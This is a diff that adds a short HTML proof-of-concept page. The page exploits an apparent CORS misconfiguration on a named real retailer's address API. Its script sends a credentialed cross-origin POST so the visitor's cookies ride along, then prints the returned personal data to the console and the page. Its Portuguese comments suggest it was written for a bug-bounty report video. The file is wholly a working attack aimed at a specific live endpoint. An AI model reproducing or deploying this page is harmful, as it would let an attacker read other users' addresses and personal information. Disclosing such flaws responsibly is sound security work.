@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS Exploit PoC</title>
+</head>
+<body>
+    <h1>CORS Exploit - PII Leak Test</h1>
+    <p>Check the console (F12) to see the exfiltrated data.</p>
+    
+    <script>
+        // A URL vulnerável que você encontrou
+        var targetUrl = "https://www.temu.com/br/api/bg-origenes/address/edit/page/config/";
+
+        var xhr = new XMLHttpRequest();
+        xhr.open("POST", targetUrl, true);
+
+        // Força o navegador a enviar os cookies da vítima (Access-Control-Allow-Credentials)
+        xhr.withCredentials = true; 
+
+        xhr.onreadystatechange = function() {
+            if (xhr.readyState == 4) {
+                if (xhr.status == 200) {
+                    console.log("SUCCESS! Data Exfiltrated:");
+                    console.log(xhr.responseText);
+                    // Exibe na tela para o vídeo do analista ver
+                    document.body.innerHTML += "<h2>Extracted Data:</h2><pre>" + xhr.responseText + "</pre>";
+                } else {
+                    console.log("Failed. Status: " + xhr.status);
+                }
+            }
+        };
+
+        xhr.send();
+    </script>
+</body>
+</html>
